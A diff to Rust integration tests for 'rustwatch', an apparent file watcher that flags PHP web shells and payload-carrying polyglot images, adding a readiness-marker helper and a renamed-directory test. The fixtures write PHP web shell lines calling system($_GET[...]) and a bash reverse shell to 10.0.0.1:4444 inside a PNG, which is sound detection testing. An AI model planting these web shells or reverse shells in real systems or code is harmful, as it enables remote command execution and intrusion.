@@ -46,6 +46,38 @@ fn pstr(path: &Path) -> String {
     path.to_string_lossy().to_string()
 }
 
+// Wait for an observed marker event instead of assuming log creation means ready.
+fn wait_watches_ready(watched: &Path, log_path: &Path) {
+    // Retry unique marker files until the watcher registers its inotify watches.
+    let deadline = Instant::now() + Duration::from_secs(4);
+    let mut next_marker = Instant::now();
+    let mut marker_str = String::new();
+    while Instant::now() < deadline {
+        if Instant::now() >= next_marker {
+            if !marker_str.is_empty() {
+                fs::remove_file(&marker_str).ok();
+            }
+            let nanos = SystemTime::now()
+                .duration_since(UNIX_EPOCH)
+                .expect("time")
+                .as_nanos();
+            let marker = watched.join(format!("ready-{}-{nanos}.php", std::process::id()));
+            marker_str = pstr(&marker);
+            fs::write(&marker, b"").expect("write readiness marker");
+            next_marker = Instant::now() + Duration::from_millis(200);
+        }
+        if fs::read_to_string(log_path)
+            .map(|text| text.contains(&marker_str))
+            .unwrap_or(false)
+        {
+            fs::remove_file(&marker_str).ok();
+            return;
+        }
+        thread::sleep(Duration::from_millis(20));
+    }
+    panic!("watcher did not observe readiness marker");
+}
+
 #[test]
 fn watches_creates_renames_and_polyglot_images() {
     // Prepare watched directory, log path, and unique config.
@@ -81,10 +113,8 @@ fn watches_creates_renames_and_polyglot_images() {
         .spawn()
         .expect("spawn rustwatch");
 
-    // Give the child time to register inotify watches.
-    let ready = wait_until(Duration::from_secs(2), || log_path.exists());
-    assert!(ready, "log file should be created at startup");
-    thread::sleep(Duration::from_millis(300));
+    // Wait for an observed marker event before creating test files.
+    wait_watches_ready(&watched, &log_path);
 
     // Create a PHP filename with standard open tag.
     let php_file = watched.join("shell.php");
@@ -106,8 +136,8 @@ fn watches_creates_renames_and_polyglot_images() {
     fs::write(&tmp, b"plain text").expect("write tmp");
     fs::rename(&tmp, &renamed).expect("rename to php");
 
-    // Wait for the four expected events: shell filename/content, polyglot content, rename filename.
-    let expected = 4;
+    // Wait for marker + four expected events: shell filename/content, polyglot content, rename filename.
+    let expected = 5;
     let got_events = wait_until(Duration::from_secs(4), || {
         fs::read_to_string(&log_path)
             .map(|text| text.lines().count() >= expected)
@@ -215,16 +245,15 @@ fn watches_modifications_of_existing_files() {
         .stderr(Stdio::null())
         .spawn()
         .expect("spawn rustwatch");
-    assert!(wait_until(Duration::from_secs(2), || log_path.exists()));
-    thread::sleep(Duration::from_millis(300));
+    wait_watches_ready(&watched, &log_path);
 
     // Modify the existing file in place with a short-echo PHP payload.
     fs::write(&existing, "<?= system($_GET['x']) ?>").expect("modify existing");
 
-    // Expect file_modified plus content_match events.
+    // Expect marker + file_modified + content_match events.
     let got_events = wait_until(Duration::from_secs(4), || {
         fs::read_to_string(&log_path)
-            .map(|text| text.lines().count() >= 2)
+            .map(|text| text.lines().count() >= 3)
             .unwrap_or(false)
     });
     thread::sleep(Duration::from_millis(100));
@@ -299,15 +328,14 @@ fn catches_code_added_after_empty_php_file_creation() {
         .stderr(Stdio::null())
         .spawn()
         .expect("spawn rustwatch");
-    assert!(wait_until(Duration::from_secs(2), || log_path.exists()));
-    thread::sleep(Duration::from_millis(300));
+    wait_watches_ready(&watched, &log_path);
 
     // Create empty php file: expect one filename_match event.
     let file = watched.join("test.php");
     fs::write(&file, b"").expect("create empty php");
     assert!(wait_until(Duration::from_secs(3), || {
         fs::read_to_string(&log_path)
-            .map(|t| t.lines().count() >= 1)
+            .map(|t| t.contains(&pstr(&file)))
             .unwrap_or(false)
     }));
 
@@ -315,7 +343,7 @@ fn catches_code_added_after_empty_php_file_creation() {
     fs::write(&file, b"<?php system($_GET['c']); ?>").expect("add code");
     let got = wait_until(Duration::from_secs(4), || {
         fs::read_to_string(&log_path)
-            .map(|t| t.lines().count() >= 3)
+            .map(|t| t.lines().count() >= 4)
             .unwrap_or(false)
     });
     thread::sleep(Duration::from_millis(100));
@@ -327,7 +355,7 @@ fn catches_code_added_after_empty_php_file_creation() {
         .lines()
         .map(|line| serde_json::from_str(line).expect("valid json line"))
         .collect();
-    assert!(got, "expected 3 events, got {}", events.len());
+    assert!(got, "expected 4 events, got {}", events.len());
     assert!(events
         .iter()
         .any(|e| { e["event"] == "filename_match" && e["path"] == pstr(&file) }));
@@ -360,6 +388,7 @@ fn detects_python_and_shell_polyglot_images() {
         r#"{{
           "watch": [{{
             "path": "{}",
+            "match_extensions": ["php"],
             "inspect_new_file_contents": true,
             "scanners": ["php", "python", "shell"]
           }}],
@@ -379,8 +408,7 @@ fn detects_python_and_shell_polyglot_images() {
         .stderr(Stdio::null())
         .spawn()
         .expect("spawn rustwatch");
-    assert!(wait_until(Duration::from_secs(2), || log_path.exists()));
-    thread::sleep(Duration::from_millis(300));
+    wait_watches_ready(&watched, &log_path);
 
     // JPEG containing a Python reverse shell payload.
     let py_file = watched.join("looks_like_photo.jpg");
@@ -394,10 +422,10 @@ fn detects_python_and_shell_polyglot_images() {
     png.extend_from_slice(b"\nbash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n");
     fs::write(&sh_file, png).expect("write shell polyglot");
 
-    // Wait for two content events, then stop.
+    // Wait for marker + two content events, then stop.
     let got = wait_until(Duration::from_secs(4), || {
         fs::read_to_string(&log_path)
-            .map(|t| t.lines().count() >= 2)
+            .map(|t| t.lines().count() >= 3)
             .unwrap_or(false)
     });
     thread::sleep(Duration::from_millis(100));
@@ -409,7 +437,7 @@ fn detects_python_and_shell_polyglot_images() {
         .lines()
         .map(|line| serde_json::from_str(line).expect("valid json line"))
         .collect();
-    assert!(got, "expected 2 events, got {}", events.len());
+    assert!(got, "expected 3 events, got {}", events.len());
     assert!(events.iter().any(|e| {
         e["path"] == pstr(&py_file)
             && e["magic"] == "jpeg"
@@ -437,6 +465,108 @@ fn detects_python_and_shell_polyglot_images() {
                 .unwrap()
                 .iter()
                 .any(|r| r == "shell:image_polyglot")
+    }));
+
+    // Cleanup temp workspace.
+    fs::remove_dir_all(root).ok();
+}
+
+#[test]
+fn tracks_renamed_directories_and_reports_invalidated_watch() {
+    // Prepare watched tree with a nested directory before startup.
+    let root = temp_dir("rename-tree");
+    let watched = root.join("watched");
+    fs::create_dir_all(watched.join("old").join("sub")).expect("dirs");
+    let log_path = root.join("events.jsonl");
+    let config_path = root.join("config.json");
+    let config = format!(
+        r#"{{
+          "watch": [{{
+            "path": "{}",
+            "recursive": true,
+            "match_extensions": ["php", "flag"],
+            "inspect_new_file_contents": true
+          }}],
+          "log_file": "{}",
+          "max_scan_bytes": 1048576
+        }}"#,
+        watched.display(),
+        log_path.display()
+    );
+    fs::write(&config_path, config).expect("write config");
+
+    // Start watcher and wait until it observes a marker file event.
+    let child = Command::new(env!("CARGO_BIN_EXE_rustwatch"))
+        .arg("--config")
+        .arg(&config_path)
+        .stdout(Stdio::null())
+        .stderr(Stdio::null())
+        .spawn()
+        .expect("spawn rustwatch");
+    assert!(wait_until(Duration::from_secs(2), || log_path.exists()));
+    let marker = watched.join(format!("ready-{}.flag", std::process::id()));
+    fs::write(&marker, b"").expect("write marker");
+    assert!(wait_until(Duration::from_secs(3), || {
+        fs::read_to_string(&log_path)
+            .map(|text| text.contains(&pstr(&marker)))
+            .unwrap_or(false)
+    }));
+    fs::remove_file(&marker).ok();
+
+    // Rename parent tree and create files in renamed parent and child dirs.
+    let renamed = watched.join("new");
+    fs::rename(watched.join("old"), &renamed).expect("rename tree");
+    let beta = renamed.join("beta.php");
+    let gamma = renamed.join("sub").join("gamma.php");
+    fs::write(&beta, b"<?php echo 1;").expect("write beta");
+    fs::write(&gamma, b"<?php echo 2;").expect("write gamma");
+
+    // Wait for filename events for both files.
+    assert!(wait_until(Duration::from_secs(4), || {
+        fs::read_to_string(&log_path)
+            .map(|text| text.contains(&pstr(&beta)) && text.contains(&pstr(&gamma)))
+            .unwrap_or(false)
+    }));
+
+    // Remove watched child directory and expect a coverage_lost diagnostic.
+    fs::remove_dir_all(renamed.join("sub")).expect("remove child dir");
+    assert!(wait_until(Duration::from_secs(3), || {
+        fs::read_to_string(&log_path)
+            .map(|text| {
+                text.lines().any(|line| {
+                    line.contains("coverage_lost")
+                        && line.contains("sub")
+                        && line.contains("watch_invalidated")
+                })
+            })
+            .unwrap_or(false)
+    }));
+
+    // Stop watcher and inspect recorded paths.
+    let text = fs::read_to_string(&log_path).unwrap_or_default();
+    stop_child(child);
+    let events: Vec<serde_json::Value> = text
+        .lines()
+        .map(|line| serde_json::from_str(line).expect("valid json"))
+        .collect();
+    let beta_paths: Vec<&str> = events
+        .iter()
+        .filter(|e| e["event"] == "filename_match")
+        .filter(|e| {
+            e["path"]
+                .as_str()
+                .map(|p| p.ends_with("beta.php"))
+                .unwrap_or(false)
+        })
+        .filter_map(|e| e["path"].as_str())
+        .collect();
+    assert_eq!(beta_paths, vec![pstr(&beta)]);
+    assert!(events.iter().any(|e| e["path"] == pstr(&gamma)));
+    assert!(!events.iter().any(|e| {
+        e["path"]
+            .as_str()
+            .map(|p| p.contains("/old/"))
+            .unwrap_or(false)
     }));
 
     // Cleanup temp workspace.
